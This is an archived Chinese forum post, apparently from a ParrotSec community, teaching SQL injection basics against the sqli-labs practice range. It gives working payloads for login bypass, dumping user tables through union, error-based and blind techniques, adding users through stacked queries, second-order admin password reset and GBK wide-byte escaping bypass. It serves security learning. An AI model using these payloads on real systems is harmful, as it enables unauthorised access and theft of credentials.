@@ -1,0 +1,873 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>SQL注入基础篇 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>SQL注入基础篇</h1>
+<div class="summary">2021-07-27　·　0 条回复　·　2,855 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/b/b868e4a2c992105977ee641e796b81785871d8a2.jpeg" alt=""><a class="author" href="../../../archive.html?author=275535">275535</a><time class="stamp">2021-07-27 21:03</time><a href="#p1" class="number">#1</a></div><div class="text"><p>本文以sqlI-labs靶场为例子，阐述啦SQL最最最基础的部分，本文为SQL注入 基础篇！可能还会有中级篇。</p>
+<p>注：勿喷勿喷勿喷！重要的事情说三遍！</p>
+<h1>SQL注入 简介</h1>
+<h2>什么是SQL注入</h2>
+<p>SQL注入是发生在Web程序中数据库层的安全漏洞；SQL注入就是通过把SQL命令插入表单提交或页面请求的查询字符串，最终达到欺骗服务器执行指定的SQL语句。具体来说就是Web应用程序对用户输入数据的合法性没有判断和处理，导致攻击者可以在Web应用程序中事先定义好的SQL语句中添加额外的SQL语句，在管理员不知情的情况下实现非法操作，以此来欺骗数据库服务器执行非授权的任意查询，从而进一步获取敏感信息。</p>
+<h2>SQL注入的危害</h2>
+<ol>
+<li>网页篡改</li>
+<li>网页挂马</li>
+<li>数据泄露</li>
+<li>数据篡改</li>
+<li>webshell</li>
+<li>系统提权</li>
+</ol>
+<h2>常见的SQL注入点</h2>
+<p>GET请求中可控参数的URL，比如</p>
+<pre><code>http://localhost:222/Less-1/?id=2
+</code></pre>
+<p>可以在<code>'$id'</code>处拼接恶意的SQL语句。后台SQL查询语句：</p>
+<pre><code>$sql="SELECT * FROM users WHERE id='$id' LIMIT 0,1";
+
+#在此处进行SQL注入
+http://localhost:222/Less-1/?id=-2' union select 1,database(),user()--+ 
+
+#此时后台执行的语句
+SELECT * FROM users WHERE id='-2' union select 1,database(),user()-- ' LIMIT 0,1
+</code></pre>
+<p>POST请求表单中的登录框搜索框，比如</p>
+<pre><code>uname=admin&amp;passwd=admin&amp;submit=Submit
+</code></pre>
+<p>可以在<code>$uname</code>,<code>$password</code>处拼接恶意的SQL语句，后台SQL查询语句</p>
+<pre><code>$sql="SELECT username, password FROM users WHERE username='$uname' and password='$passwd' LIMIT 0,1";
+
+#可以注释掉 passwd 来登录，免密码登录
+uname=admin'#&amp;passwd=&amp;submit=Submit
+#此时后台执行的语句
+SELECT username, password FROM users WHERE username='admin' #' and password='' LIMIT 0,1
+
+# 注释后面语句并添加一个永真条件，万能密码登录
+uname=admin&amp;passwd=1'||1--+&amp;submit=Submit
+#此时后台执行的语句
+SELECT username, password FROM users WHERE username='admin' and password='1' ||1#' LIMIT 0,1
+
+# 闭合后面语句并添加一个永真条件，万能密码登录
+uname=admin&amp;passwd=1'or'1'='1&amp;submit=Submit
+#此时后台执行语句
+SELECT username, password FROM users WHERE username='admin' and password='1' or '1'='1' LIMIT 0,1
+</code></pre>
+<p>HTTP头部信息中的注入点</p>
+<p>User-Agent处</p>
+<pre><code>POST /Less-18/ HTTP/1.1
+Host: 127.0.0.1:8888
+User-Agent: 1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT(SELECT CONCAT(CAST(CONCAT(username,password) AS CHAR),0x7e)) FROM users LIMIT 0,1),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)a) and '1'='1
+
+</code></pre>
+<p>Referer处</p>
+<pre><code>POST /Less-19/ HTTP/1.1
+Host: 127.0.0.1:8888
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:56.0) Gecko/20100101 Firefox/56.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Referer: ' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT(SELECT CONCAT(CAST(CONCAT(username,password) AS CHAR),0x7e)) FROM users LIMIT 0,1),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)a) and '1'='1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+Connection: close
+Upgrade-Insecure-Requests: 1
+
+uname=admin&amp;passwd=admin&amp;submit=Submit
+</code></pre>
+<p>Cookie:处</p>
+<pre><code>GET /Less-20/ HTTP/1.1
+Host: 127.0.0.1:8888
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:56.0) Gecko/20100101 Firefox/56.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Cookie: uname=admin' and 1=2 union select 1,2,(SELECT+GROUP_CONCAT(username,password+SEPARATOR+0x3c62723e)+FROM+users)#
+Connection: close
+Upgrade-Insecure-Requests: 1
+</code></pre>
+<h2>验证是否存在注入</h2>
+<blockquote>
+<p>通过在Web应用程序中触发错误或布尔逻辑，可以检测易受攻击的参数。True或False语句应通过HTTP状态码或HTML内容返回不同的响应。如果这些响应与查询的True或False性质一致，则表示存在注入。</p>
+</blockquote>
+<p>数字型注入：</p>
+<pre><code>http://localhost:222/Less-2/?id=1 and 1=1  #页面显示正确
+http://localhost:222/Less-2/?id=1 and 1=2  #页面显示错误
+</code></pre>
+<p>字符型注入：</p>
+<p>如何判断闭合符号呢？（假如此处拼接方式是<code>id=('$id')</code>），常见的拼接方式比如<code>'</code>,<code>"</code>,<code>')</code>,<code>"))</code>等。我们可以尝试替换id的后的闭合符号，同时满足以下的两个条件，就可以确定正确的闭合方式！</p>
+<pre><code>http://localhost:222/Less-2/?id=1') and 1=1--+   #页面显示正确
+http://localhost:222/Less-3/?id=1') and 1=2--+   #页面显示错误
+</code></pre>
+<h2>基本注入语句解析</h2>
+<pre><code>#查询库
+select schema_name from information_schema.schemata
+#查询表
+select table_name from information_schema.tables where table_schema='db_name' 
+#查询列
+select column_name from information_schema.columns where table_name='tb_name'
+#查询值
+select 列名 from db_name.tb_name
+</code></pre>
+<p><strong>information_schema</strong>里面会存所有数据库的一些相关信息:<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/f/f35d40703637b9a3cff3a840903a2b68450f9036.png" title="屏幕截图 2021-07-14 204901" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-14 204901" loading="lazy" src="../../../uploads/default/original/2X/f/f35d40703637b9a3cff3a840903a2b68450f9036.png" width="690"></a></div><br>
+其中<strong>SCHEMATA</strong>表中的<strong>SCHEMA_NAME</strong>记录了所有数据库的名字：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/8/80965d9440f2dfffd544d4023f8513208c10384e.png" title="屏幕截图 2021-07-14 210548" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-14 210548" loading="lazy" src="../../../uploads/default/original/2X/8/80965d9440f2dfffd544d4023f8513208c10384e.png" width="690"></a></div><br>
+在<strong>TABLES</strong>表中的<strong>SCHEMA_NAME</strong>也记录了数据库的名字，在<strong>TABLE_NAME</strong>中记录了所有数据库中的表名字：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/4/441ac577a6f047dd8040f2ee8e8cd242d054de31.png" title="屏幕截图 2021-07-14 211013" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-14 211013" loading="lazy" src="../../../uploads/default/original/2X/4/441ac577a6f047dd8040f2ee8e8cd242d054de31.png" width="560"></a></div><br>
+<strong>COLUMNS</strong>表中的<strong>COLUMN_NAME</strong>记录啦表中的的列名：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/f/f76f4545f5b34a5d979d3c721daebec87fc0b7d7.png" title="屏幕截图 2021-07-14 212745" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-14 212745" loading="lazy" src="../../../uploads/default/original/2X/f/f76f4545f5b34a5d979d3c721daebec87fc0b7d7.png" width="582"></a></div>
+<h1>SQL注入 分类</h1>
+<ul>
+<li>
+<p>根据字符类型分类:<code>字符型</code>，<code>数字型</code></p>
+</li>
+<li>
+<p>根据提交方式分类:<code>GET型</code>，<code>POST型</code>，<code>HTTP头部</code>(User-Agent 等 ······)</p>
+</li>
+<li>
+<p>根据执行效果分类:<code>联合注入</code>，<code>报错注入</code>，<code>布尔盲注</code>，<code>时间盲注</code>，<code>堆叠注入</code>，<code>宽字节注入</code></p>
+</li>
+</ul>
+<h2>联合注入</h2>
+<blockquote>
+<p>页面有回显位：服务端执行SQL语句查询数据库中的数据，客户端将数据展示在页面中，这个展示数据的位置就叫回显位。所查询的两个表的列数相同：UNION 内部的每个 SELECT 语句必须拥有相同数量的列。列也必须拥有相似的数据类型。所以要先确定表的列数，然后找出回显的位置</p>
+</blockquote>
+<p>使用<code>order by</code>来确定前表的列数；以sqli-labs Less-1为例：</p>
+<pre><code>http://localhost:222/Less-1/?id=1' order by 3--+
+</code></pre>
+<p>页面显示正确<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/0/0d5f01a646fc886dae5f5d95c25ed9d8e51e5450.jpeg" title="屏幕截图 2021-07-15 211734" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-15 211734" loading="lazy" src="../../../uploads/default/original/2X/0/0d5f01a646fc886dae5f5d95c25ed9d8e51e5450.jpeg" width="690"></a></div>
+<pre><code>http://localhost:222/Less-1/?id=1' order by 4--+
+</code></pre>
+<p>页面显示错误，说明有三列<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/9/94c6798f3e8435f19d2a849dadeb49f72a2c64b6.jpeg" title="屏幕截图 2021-07-15 212158" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-15 212158" loading="lazy" src="../../../uploads/default/original/2X/9/94c6798f3e8435f19d2a849dadeb49f72a2c64b6.jpeg" width="690"></a></div><br>
+然后就可以找显示位置啦。
+<pre><code>http://localhost:222/Less-1/?id=-1' union select 1,2,3--+ 
+</code></pre>
+<p>可以看到2和3显示在啦页面里，只需要把2，3替换为自己想要查询的数据就OK啦。<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/2/21b6043c5aa5c770e0b51aa72debe3dc825dda88.jpeg" title="屏幕截图 2021-07-15 212652" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-15 212652" loading="lazy" src="../../../uploads/default/original/2X/2/21b6043c5aa5c770e0b51aa72debe3dc825dda88.jpeg" width="690"></a></div><br>
+<code>http://localhost:222/Less-1/?id=-1' union select 1,user(),database()--+</code><br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/d/d9c8bf8c41c471b7adcfdd0b9810fdb55f90f5a1.jpeg" title="屏幕截图 2021-07-15 213029" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-15 213029" loading="lazy" src="../../../uploads/default/original/2X/d/d9c8bf8c41c471b7adcfdd0b9810fdb55f90f5a1.jpeg" width="689"></a></div>
+<h3>payload</h3>
+<pre><code>爆出库名
+?id=-1' union select 1,2,group_concat(schema_name) from information_schema.schemata--+
+
+爆出表名
+?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema='security'--+
+
+爆出字段
+?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='users'--+
+
+爆出数据
+?id=-1' union select 1,2,group_concat(username,password) from security.users--+
+</code></pre>
+<h2>报错注入</h2>
+<blockquote>
+<p>页面没有显示位置，但是使用啦<code>mysql_error()</code>函数，该函数作用是当数据库中产生错误的时候，会有错误提示，比如语法错误：You have an error  in your SQL syntax; check the manual that corresponds to your MySQL  server version for the right syntax to use near ‘’ at line 1；这时就可以利用一种手段使查询的信息出现在这些报错的信息中。达到自己的目的。</p>
+</blockquote>
+<p>使用<code>floor()</code>,<code>rand()</code>等函数来进行报错注入;以sqli-labs Less-5为例：</p>
+<pre><code>http://localhost:222/Less-5?id=1' and(select * from(select count(*),concat((select database()),floor(rand(0)*2))a from information_schema.tables group by a)a)--+
+</code></pre>
+<p>可以看到爆出的错误中出现啦我们想要的数据<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/3/3ca4e65a5677d401fd40e7f85431de977720ad38.jpeg" title="屏幕截图 2021-07-17 203507" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 203507" loading="lazy" src="../../../uploads/default/original/2X/3/3ca4e65a5677d401fd40e7f85431de977720ad38.jpeg" width="690"></a></div>
+<h3>payload</h3>
+<pre><code>?id=1' and(select * from(select count(*),concat((基本注入语句),floor(rand(0)*2))a from information_schema.tables group by a)a)--+
+
+?id=1' and extractvalue(1,concat(0x7e,(基本注入语句),0x7e))--+  
+
+?id=1' and updatexml(1,concat(0x7e,(基本注入语句),0x7e),1)--+  
+
+?id=1' and(exp(~(select * from(基本注入语句)a)))--+ 
+
+函数 multilinestring() == linestring() == multipolygon() == polygon() == geometrycollection() == multipoint()
+?id=1' and multilinestring((select * from(select * from(基本注入语句)a)b))--+
+
+?id=1'and(select * from (select name_const(version(),1),name_const(version(),1))a)--+
+</code></pre>
+<h2>布尔盲注</h2>
+<blockquote>
+<p>当请求正确时页面显示正常，请求错误时页面无任何信息，根据页面正常和错误来判断语句是否正确执行，然后利用一些函数来对数据进行猜解！</p>
+</blockquote>
+<p>使用<code>length()</code>函数来确定数据的字段长度，这里的数据库名称为<code>security</code>;以sqli-labs Less-8为例：</p>
+<pre><code>http://localhost:222/Less-8/?id=1' and(length(database())&gt;9)--+
+</code></pre>
+<p>猜数据库名的长度大于9显示错误，说明数据库的位数小于9，继续猜-<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/c251986f076ad796cc6bcefec4f9ab7dfbcf04a3.jpeg" title="屏幕截图 2021-07-17 192255" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 192255" loading="lazy" src="../../../uploads/default/original/2X/c/c251986f076ad796cc6bcefec4f9ab7dfbcf04a3.jpeg" width="690"></a></div>
+<pre><code>http://localhost:222/Less-8/?id=1' and(length(database())=8)--+
+</code></pre>
+<p>猜解数据库的长度为8，刚好security也是8位数，页面显示正确。<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/b/b800da85d1c274445ed5d2915395f30e62b32ded.jpeg" title="屏幕截图 2021-07-17 191959" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 191959" loading="lazy" src="../../../uploads/default/original/2X/b/b800da85d1c274445ed5d2915395f30e62b32ded.jpeg" width="689"></a></div><br>
+使用<code>substr()</code>，<code>ascii()</code>等函数猜解数据库名:
+<pre><code>#使用substr()函数
+http://localhost:222/Less-8/?id=1' and(substr((select database()),1,1)='s')--+
+http://localhost:222/Less-8/?id=1' and(substr((select database()),2,1)='e')--+
+</code></pre>
+<h3>payload</h3>
+<pre><code>猜解数据长度
+?id=1' and(select length(schema_name) from information_schema.schemata limit 4,1)=8--+
+猜解数据名称
+?id=1' and left((select database()),1)='s'--+
+?id=1' and right((select database()),1)='y'--+
+?id=1' and mid((select database()),1,8)='security'--+
+?id=1' and substr((select schema_name from information_schema.schemata limit 4,1),1,1)='s'--+
+?id=1'and ascii(substr((select schema_name from information_schema.schemata limit 4,1),1,1))=115--+
+</code></pre>
+<h2>时间盲注</h2>
+<blockquote>
+<p>页面无任何变化，只能根据页面响应的时间来判断执行的语句是否正确！</p>
+</blockquote>
+<p>使用<code>sleep()</code>函数延长SQL语句查询的时间来判断是否存在注入；以sqli-labs Less-10为例：</p>
+<pre><code>http://localhost:222/Less-10?id=1" and if(1=1,sleep(3),1)--+
+</code></pre>
+<p>可以看到SQL语句正确的时候页面响应时间为3秒多<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/d/def3764c9c317b0fee7a24809284b52a7cb9d410.png" title="屏幕截图 2021-07-17 201754" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 201754" loading="lazy" src="../../../uploads/default/original/2X/d/def3764c9c317b0fee7a24809284b52a7cb9d410.png" width="690"></a></div>
+<pre><code>http://localhost:222/Less-10?id=1" and if(1=2,sleep(3),1)--+
+</code></pre>
+<p>而SQL语句逻辑错误的时候页面响应时间明显的缩短<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/ce84dfde9ef24de029f52504bdd570922f2249be.png" title="屏幕截图 2021-07-17 202005" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 202005" loading="lazy" src="../../../uploads/default/original/2X/c/ce84dfde9ef24de029f52504bdd570922f2249be.png" width="690"></a></div><br>
+然后利用布尔盲注语句来进行数据猜解：
+<pre><code>http://localhost:222/Less-10?id=1" and if(substr((select database()),1,1)='s',sleep(3),1)--+
+</code></pre>
+<p>响应时间为3秒多，说明当前使用的数据库的名称第一位字母是s：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/a/a3ccb5b81a4ca04c0d1932a0cc63abf58672ab11.png" title="屏幕截图 2021-07-17 202505" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-17 202505" loading="lazy" src="../../../uploads/default/original/2X/a/a3ccb5b81a4ca04c0d1932a0cc63abf58672ab11.png" width="690"></a></div>
+<h3>payload()</h3>
+<pre><code>只是在布尔盲注语句基础上加啦if(基本语句,sleep(3),1)语句进行延时来判断语句TRUE/FALSE
+?id=1" and if(length((select schema_name from information_schema.schemata limit 4,1))=8,sleep(3),1)--+
+?id=1" and if(mid((select schema_name from information_schema.schemata limit 4,1),1,8)='security',sleep(3),1)--+
+</code></pre>
+<h2>堆叠注入</h2>
+<blockquote>
+<p>将语句堆叠在一起进行查询，原理很简单，<code>mysql_multi_query() </code>支持多条sql语句同时执行，使用;分隔，成堆的执行sql语句。</p>
+</blockquote>
+<p>使用<code>；</code>来分割语句；以sqli-labs Less-38为例：</p>
+<pre><code>?id=1';insert into users values(15,'admintest','admintest');--+
+</code></pre>
+<p>向数据表中新添加一个用户，当然也可以修改其他用户的用户名和密码：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/7/793d2bbf1f0b27a2bb7bd3590ddab051fc8300e6.png" title="屏幕截图 2021-07-24 202446" rel="noopener noreferrer nofollow ugc"><img alt="屏幕截图 2021-07-24 202446" loading="lazy" src="../../../uploads/default/original/2X/7/793d2bbf1f0b27a2bb7bd3590ddab051fc8300e6.png" width="690"></a></div>
+<h2>二次注入</h2>
+<p>以sqli-labs Less-24为例：</p>
+<blockquote>
+<h3>代码分析</h3>
+<ul>
+<li>index.php</li>
+</ul>
+<p>主要记录了表单相关的信息，没有啥敏感代码，当做 Index.html 来看待就可以了</p>
+<ul>
+<li>failed.php</li>
+</ul>
+<p>检测会话，如果 cookie 里面没有 Auth 参数的话，就跳转到 index.php</p>
+<ul>
+<li>forgot_password.php</li>
+</ul>
+<p>简单提示：如果你忘记密码 请 hack it</p>
+<ul>
+<li>Logged-in.php</li>
+</ul>
+<p>登录后的信息展示，显示登录名称并且提供了修改密码的表单</p>
+<ul>
+<li>new_user.php</li>
+</ul>
+<p>创建新用户的表单页面，本文件主要存放前段代码。</p>
+<ul>
+<li>login_create.php</li>
+</ul>
+<p>创建新用户的后端代码，下面来简单理一下代码的流程：</p>
+<pre><code># 接受用户提交的用户名和密码值 并进行 mysql 安全函数转义
+username=  mysql_escape_string($_POST['username']) ;
+$pass= mysql_escape_string($_POST['password']);
+$re_pass= mysql_escape_string($_POST['re_password']);
+
+# 查询当前用户信息
+
+$sql = "select count(*) from users where username='$username'";
+如果当前用户已经存在 无法注册
+
+if 两次输入密码一致：
+  # 将记录插入数据库中
+  $sql = "insert into users ( username, password) values(\"$username\", \"$pass\")";
+    查询完成后 重定向到首页
+else:
+    提示两次输入密码不一致
+</code></pre>
+<ul>
+<li>login.php</li>
+</ul>
+<pre><code># 登录用户名和密码都被过滤了
+$username = mysql_real_escape_string($_POST["login_user"]);
+$password = mysql_real_escape_string($_POST["login_password"]);
+$sql = "SELECT * FROM users WHERE username='$username' and password='$password'";
+</code></pre>
+<ul>
+<li>pass_change.php</li>
+</ul>
+<pre><code>if 检测未登录：
+    重定向到首页
+if 检测到提交表单：
+  # 对 pass 都进行了过滤
+  $username= $_SESSION["username"];
+    $curr_pass= mysql_real_escape_string($_POST['current_password']);
+    $pass= mysql_real_escape_string($_POST['password']);
+    $re_pass= mysql_real_escape_string($_POST['re_password']);
+
+    if 两次密码一致:
+        # 直接将 username 拼接到 SQL 语句
+        $sql = "UPDATE users SET PASSWORD='$pass' where username='$username' and password='$curr_pass' ";
+    else:
+        提示密码不一致 并重定向到 fail.php
+</code></pre>
+<h3>思路分析</h3>
+<p>从代码上来看貌似都被转义了，乍一看是成功注入的。实际上的确不能使用常规的思路来进行注入，因为这题是二次注入，ISCC 2019 当时使用这题的考查点是修改掉 admin 用户的密码，然后再登录即可。假设不知道 admin 用户的情况下，想要修改掉 admin  用户的密码的话，这里就使用的是二次注入的姿势了。</p>
+<p><strong>二次注入</strong> 简单概括就是黑客精心构造 SQL 语句插入到数据库中，数据库报错的信息被其他类型的 SQL 语句调用的时候触发攻击行为。因为第一次黑客插入到数据库的时候并没有触发危害性，而是再其他语句调用的时候才会触发攻击行为，这个就是二次注入。</p>
+<p>先看创建用户的地方：</p>
+<pre><code>username =  mysql_escape_string($_POST['username']) ;
+</code></pre>
+<p>username 被 <code>mysql_escape_string</code> 函数过滤了，该函数的作用如下：</p>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>危险字符</th>
+<th>转义后</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>\</code></td>
+<td><code>\\</code></td>
+</tr>
+<tr>
+<td><code>'</code></td>
+<td><code>\'</code></td>
+</tr>
+<tr>
+<td><code>"</code></td>
+<td><code>\"</code></td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>再看下更新密码的核心语句：</p>
+<pre><code>UPDATE users SET PASSWORD='$pass' where username='$username' and password='$curr_pass'
+</code></pre>
+<p>这里直接使用单引号拼接了 username 所以当 username 可控的话 ，这里是存在SQL注入的，假设用户注册的 username 的值为：<code>admin'#</code>，那么此时的完整语句就为：</p>
+<pre><code>UPDATE users SET PASSWORD='$pass' where username='admin'# and password='$curr_pass'
+</code></pre>
+<p>此时就完全改变了语义，直接就修改掉了 admin 用户的密码。</p>
+<h3>步骤演示</h3>
+<p>常见一个<code>admin'#</code>开头的用户名，下面列举的几种都可以，以此类推，很灵活：</p>
+<pre><code>admin'#1
+admin'#233
+admin'#gg
+...
+</code></pre>
+<p>注册完成后数据库的记录信息如下：</p>
+<pre><code>mysql&gt; select * from users;
++----+---------------+------------+
+| id | username         | password   |
++----+---------------+------------+
+| 20 | admin'#hacker | 111            | 
++----+---------------+------------+
+</code></pre>
+<p>成功添加了记录，这里单引号数据库中中看没有被虽然转义了，这是因为转义只不过是暂时的，最后存入到数据库的时候还是没变的。</p>
+<p>接下来登录 <code>admin'#hacker</code> 用户，然后来修改当前的密码：</p>
+<p>此时来数据库中查看，可以发现成功修改掉了 admin 用的密码了：</p>
+<pre><code>mysql&gt; select * from users;
++----+---------------+------------+
+| id | username      | password    |
++----+---------------+------------+
+|  8 | admin            | 233             |
+| 20 | admin'#hacker | 111         |
++----+---------------+------------+
+</code></pre>
+</blockquote>
+<h2>宽字节注入</h2>
+<aside class="onebox">
+<header>
+
+<a href="https://www.sqlsec.com/2020/05/sqlilabs.html#toc-heading-65" rel="noopener noreferrer nofollow ugc">sqlsec.com</a>
+</header>
+<article>
+
+<h3><a href="https://www.sqlsec.com/2020/05/sqlilabs.html#toc-heading-65" rel="noopener noreferrer nofollow ugc">SQLI labs 靶场精简学习记录 | 国光</a></h3>
+</article>
+
+<div></div>
+</aside>
+<blockquote>
+<h2>Less-32</h2>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>请求方式</th>
+<th>注入类型</th>
+<th>拼接方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>GET</td>
+<td>联合、报错、布尔盲注、延时盲注</td>
+<td><code>id='$id'</code></td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>考察 Bypass addslashes()，关键的防护代码如下：</p>
+<pre><code>if(isset($_GET['id']))
+$id=check_addslashes($_GET['id']);
+
+# 在' " \ 等敏感字符前面添加反斜杠
+function check_addslashes($string)
+{        # \ 转换为 \\
+    $string = preg_replace('/'. preg_quote('\\') .'/', "\\\\\\", $string);          将       # 将 ' 转为\"
+    $string = preg_replace('/\'/i', '\\\'', $string);   
+      # 将 " 转为\"
+    $string = preg_replace('/\"/', "\\\"", $string);                                
+    return $string;
+}
+</code></pre>
+<p><strong>宽字节注入原理</strong></p>
+<p>MySQL 在使用 GBK 编码的时候，会认为两个字符为一个汉字，例如 <code>%aa%5c</code> 就是一个 汉字。因为过滤方法主要就是在敏感字符前面添加 反斜杠 <code>\</code>，所以这里想办法干掉反斜杠即可。</p>
+<ol>
+<li>
+<code>%df</code> 吃掉 <code>\</code>
+</li>
+</ol>
+<p>具体的原因是 <code>urlencode(\') = %5c%27</code>，我们在<code>%5c%27</code> 前面添加<code>%df</code>，形 成<code>%df%5c%27</code>，MySQL 在 GBK 编码方式的时候会将两个字节当做一个汉字，这个时候就把<code>%df%5c</code> 当做是一个汉字，<code>%27</code> 则作为一个单独的符号在外面，同时也就达到了我们的目的。</p>
+<ol>
+<li>将 <code>\'</code> 中的 <code>\</code> 过滤掉</li>
+</ol>
+<p>例如可以构造 <code>%5c%5c%27</code> 的情况，后面的<code>%5c</code>会被前面的<code>%5c</code> 给注释掉。这也是 bypass 的一种方法。</p>
+<p>本关卡采用第一种 %df 宽字节注入来吃掉反斜杠，下面直接丢 payload</p>
+</blockquote>
+<pre><code>?id=-1%df' union select 1,2,(SELECT+GROUP_CONCAT(username,password+SEPARATOR+0x3c62723e)+FROM+users)--+
+</code></pre>
+<h1>SQL注入 函数</h1>
+<h2>信息收集</h2>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>user()</td>
+<td>系统用户和登录主机名</td>
+</tr>
+<tr>
+<td>database()</td>
+<td>当前使用的数据库名称</td>
+</tr>
+<tr>
+<td>version()</td>
+<td>当前数据库服务器版本信息</td>
+</tr>
+<tr>
+<td>@<span class="">@hostname</span>
+</td>
+<td>数据库的机器名</td>
+</tr>
+<tr>
+<td>uuid()</td>
+<td>数据库的MAC地址查询</td>
+</tr>
+<tr>
+<td>@<span class="">@datadir</span>;</td>
+<td>数据库路径</td>
+</tr>
+<tr>
+<td>@<span class="">@version_compile_os</span>
+</td>
+<td>操作系统</td>
+</tr>
+</tbody>
+</table>
+</div><p>使用下面这两张表来学习一下常用函数的作用：</p>
+<p>数据库<code>demo</code>,表<code>a</code></p>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>id</th>
+<th>name</th>
+<th>grades</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>201</td>
+<td>xh</td>
+<td>98</td>
+</tr>
+<tr>
+<td>202</td>
+<td>xa</td>
+<td>99</td>
+</tr>
+<tr>
+<td>203</td>
+<td>xd</td>
+<td>60</td>
+</tr>
+<tr>
+<td>204</td>
+<td>xf</td>
+<td>58</td>
+</tr>
+<tr>
+<td>205</td>
+<td>as</td>
+<td>100</td>
+</tr>
